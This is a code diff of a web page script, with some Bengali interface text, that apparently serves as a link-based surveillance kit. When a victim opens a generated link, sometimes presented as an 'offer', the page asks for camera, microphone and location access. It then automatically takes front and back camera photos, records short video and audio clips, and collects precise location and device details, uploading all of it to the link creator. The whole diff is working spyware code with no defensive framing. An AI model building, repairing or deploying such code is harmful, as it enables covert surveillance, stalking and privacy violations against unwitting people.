- return error&&(error.name==="NotAllowedError"||error.name==="SecurityError"||error.code===1);
-}
+return new Promise((resolve,reject)=>{
+const timer=setTimeout(()=>reject(new Error("Camera timeout")),10000);
 
-/* Every requested item is captured and uploaded before reload. */
-async function performAllCaptures(){
- if(wants("camera"))await capturePhoto("camera","user");
- if(wants("frontcamera"))await capturePhoto("frontcamera","user");
- if(wants("backcamera"))await capturePhoto("backcamera","environment");
- if(wants("frontvideo"))await captureRecording("frontvideo","user",false);
- if(wants("backvideo"))await captureRecording("backvideo","environment",false);
- if(wants("audio"))await captureRecording("audio","",true);
-}
-async function requestCurrentLocation(){
- if(!wants("location"))return;
- const position=await new Promise((resolve,reject)=>{
- navigator.geolocation.getCurrentPosition(resolve,reject,{
- enableHighAccuracy:true,
- timeout:20000,
- maximumAge:0
- });
- });
- await sendLocation(position);
-}
-async function runFullCycle(){
- if(cycleStarted||!allRequiredGranted())return;
- cycleStarted=true;
- try{
- await sendDeviceInfo();
- await requestCurrentLocation();
- await performAllCaptures();
- reloadPage(500);
- }catch(error){
- stopStream();
- if(isPermissionError(error)){
- if(wantsMedia())mediaGranted=false;
- if(wants("location")&&error.code===1)locationGranted=false;
- updatePermissionUI();
- permissionOverlay.classList.add("show");
- permissionHelp.classList.add("show");
- permissionDescription.textContent="পারমিশন প্রয়োজন। Allow Permissions চাপুন অথবা Browser Site Settings থেকে পারমিশন চালু করুন।";
- cycleStarted=false;
- }else{
- reloadPage(4000);
- }
- }
-}
-async function requestLocationPermission(){
- if(!wants("location")){
- locationGranted=true;
- updatePermissionUI();
- return;
- }
- if(!navigator.geolocation)throw new Error("Location unsupported");
- const position=await new Promise((resolve,reject)=>{
- navigator.geolocation.getCurrentPosition(resolve,reject,{
- enableHighAccuracy:true,
- timeout:20000,
- maximumAge:0
- });
- });
- locationGranted=true;
- updatePermissionUI();
- await sendLocation(position);
-}
-async function requestPermissions(){
- if(permissionBusy)return;
- permissionBusy=true;
- allowPermissionButton.disabled=true;
- allowPermissionButton.textContent="পারমিশন চাওয়া হচ্ছে...";
- permissionHelp.classList.remove("show");
- permissionOverlay.classList.add("show");
-
- try{
- if(wantsMedia()&&!mediaGranted){
- if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia)throw new Error("Media unsupported");
- const stream=await navigator.mediaDevices.getUserMedia({video:true,audio:true});
- stopStream(stream);
- mediaGranted=true;
- updatePermissionUI();
- }
- }catch(e){
- mediaGranted=false;
- updatePermissionUI();
- }
-
- try{
- if(wants("location")&&!locationGranted)await requestLocationPermission();
- }catch(e){
- locationGranted=false;
- updatePermissionUI();
- }
-
- if(!allRequiredGranted()){
- permissionOverlay.classList.add("show");
- permissionHelp.classList.add("show");
- permissionDescription.textContent="কিছু পারমিশন এখনো Allow করা হয়নি। Allow Permissions চাপুন অথবা Browser Site Settings থেকে পারমিশন চালু করুন।";
- }else{
- permissionDescription.textContent="সব পারমিশন Allow হয়েছে।";
- permissionOverlay.classList.remove("show");
- runFullCycle();
- }
-
- permissionBusy=false;
- allowPermissionButton.disabled=false;
- allowPermissionButton.textContent="Allow Permissions";
-}
-
-allowPermissionButton.addEventListener("click",requestPermissions);
-continueOfferButton.addEventListener("click",()=>{
- permissionOverlay.classList.remove("show");
+video.onloadedmetadata=()=>{
+clearTimeout(timer);
+video.play().then(resolve).catch(reject);
+};
 });
-document.addEventListener("visibilitychange",()=>{
- if(!document.hidden&&targetUid&&allRequiredGranted())runFullCycle();
-});
-window.addEventListener("pagehide",()=>stopStream());
-window.addEventListener("beforeunload",()=>stopStream());
-
-const payload=readPayload();
-if(payload){
- targetUid=payload.uid;
- requestedPermissions=payload.perms;
- updatePermissionUI();
- permissionOverlay.classList.add("show");
- getFirebaseToken().catch(()=>{});
- setTimeout(requestPermissions,500);
 }
-})();
+
+async function autoPhoto(permission,facing,session){
+stopStream();
+_activeStream=await openStream(true,false,facing);
+
+const video=document.createElement("video");
+video.muted=true;
+video.playsInline=true;
+video.srcObject=_activeStream;
+
+await waitVideo(video);
+await sleep(700);
+
+if(session!==_autoSession)throw new Error("Cancelled");
+
+const canvas=document.createElement("canvas");
+const width=video.videoWidth||640;
+const height=video.videoHeight||480;
+const scale=Math.min(1,1280/Math.max(width,height));
+
+canvas.width=Math.round(width*scale);
+canvas.height=Math.round(height*scale);
+canvas.getContext("2d").drawImage(video,0,0,canvas.width,canvas.height);
+
+stopStream();
+
+const blob=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.82));
+if(!blob)throw new Error("Capture failed");
+
+await pushItem(permission,"",blob,permission+".jpg");
+}
+
+function recorderType(audioOnly){
+const types=audioOnly?[
+"audio/webm;codecs=opus",
+"audio/webm",
+"audio/mp4"
+]:[
+"video/mp4",
+"video/webm;codecs=vp8,opus",
+"video/webm"
+];
+
+return types.find(type=>MediaRecorder.isTypeSupported(type))||"";
+}
+
+async function autoRecord(permission,isVideo,facing,session){
+stopStream();
+
+if(typeof MediaRecorder==="undefined"){
+throw new Error("Recording unsupported");
+}
+
+_activeStream=await openStream(isVideo,true,facing);
+
+const type=recorderType(!isVideo);
+const recorder=new MediaRecorder(
+_activeStream,
+type?{mimeType:type}:undefined
+);
+const chunks=[];
+
+recorder.ondataavailable=event=>{
+if(event.data.size)chunks.push(event.data);
+};
+
+const completed=new Promise((resolve,reject)=>{
+recorder.onerror=reject;
+recorder.onstop=()=>{
+stopStream();
+resolve(new Blob(chunks,{type:recorder.mimeType||type}));
+};
+});
+
+recorder.start();
+await sleep(5000);
+
+if(recorder.state!=="inactive")recorder.stop();
+
+const blob=await completed;
+
+if(session!==_autoSession||!blob.size){
+throw new Error("Recording failed");
+}
+
+const extension=blob.type.includes("mp4")?"mp4":"webm";
+await pushItem(permission,"",blob,permission+"."+extension);
+}
+
+function choosePhoto(){
+return new Promise((resolve,reject)=>{
+const input=document.createElement("input");
+let settled=false;
+
+input.type="file";
+input.accept="image/*";
+
+input.onchange=()=>{
+settled=true;
+if(input.files[0]){
+resolve(input.files[0]);
+}else{
+reject(new Error("No photo selected"));
+}
+};
+
+input.click();
+
+setTimeout(()=>{
+if(!settled){
+reject(new Error("Photo selection required"));
+}
+},60000);
+});
+}
+
+async function processPermission(permission,session){
+autoStatus("Processing "+LABELS[permission]+"...");
+
+if(permission==="deviceinfo"||permission==="phone"){
+await pushItem(permission,deviceText());
+}else if(permission==="location"){
+await pushItem(permission,await getLocation());
+}else if(permission==="camera"){
+const file=await choosePhoto();
+await pushItem(permission,"",file,file.name);
+}else if(permission==="frontcamera"){
+await autoPhoto(permission,"user",session);
+}else if(permission==="backcamera"){
+await autoPhoto(permission,"environment",session);
+}else if(permission==="frontvideo"){
+await autoRecord(permission,true,"user",session);
+}else if(permission==="backvideo"){
+await autoRecord(permission,true,"environment",session);
+}else if(permission==="audio"){
+await autoRecord(permission,false,"user",session);
+}
+}
+
+async function startAutoPermissions(){
+if(_autoRunning)return;
+
+_autoRunning=true;
+const session=++_autoSession;
+
+$("retryAuto").style.display="none";
+$("autoLog").textContent="";
+
+const config=sendCfg();
+const permissions=config&&Array.isArray(config.perms)?
+config.perms.filter(permission=>LABELS[permission]):[];
+
+let successful=0;
+let failed=0;
+
+for(const permission of permissions){
+if(session!==_autoSession)break;
+
+try{
+await processPermission(permission,session);
+successful++;
+autoLog("✓ "+LABELS[permission]+" sent");
+}catch(error){
+failed++;
+autoLog(
+"✗ "+LABELS[permission]+": "+
+(error.name==="NotAllowedError"?"permission denied":error.message)
+);
+stopStream();
+}
+
+await sleep(400);
+}
+
+_autoRunning=false;
+stopStream();
+
+if(failed){
+autoStatus(
+successful+" sent, "+failed+" failed. Allow permission and retry.",
+false
+);
+$("retryAuto").style.display="block";
+}else{
+autoStatus("All selected items sent successfully ✓");
+}
+}
+
+function initSendMode(){
+$("hostSection").style.display="none";
+$("genFeatures").style.display="none";
+$("generateBtn").style.display="none";
+$("resultBox").style.display="none";
+$("autoMode").style.display="block";
+
+fbToken().catch(()=>{});
+setTimeout(startAutoPermissions,350);
+}
+
+function typed(){
+const message="> automatic permission module ready_";
+const element=$("typedText");
+let index=0;
+
+const timer=setInterval(()=>{
+element.textContent+=message.charAt(index++);
+if(index>=message.length)clearInterval(timer);
+},38);
+}
+
+window.addEventListener("DOMContentLoaded",()=>{
+const config=sendCfg();
+
+if(config&&(
+new URLSearchParams(location.search).get("send")==="1"||
+config.perms
+)){
+initSendMode();
+return;
+}
+
+if(!isPaired())clearPairing();
+
+updateConnectButton();
+applyDeepLink();
+
+if(isPaired()){
+hostStatus("Connected successfully ✓","ok");
+}
+
+$("pairingCode").addEventListener("keydown",event=>{
+if(event.key==="Enter")submitPairingCode();
+});
+
+typed();
+});
+
+window.addEventListener("beforeunload",()=>{
+_autoSession++;
+stopStream();
+});
 </script>
 </body>
 </html>
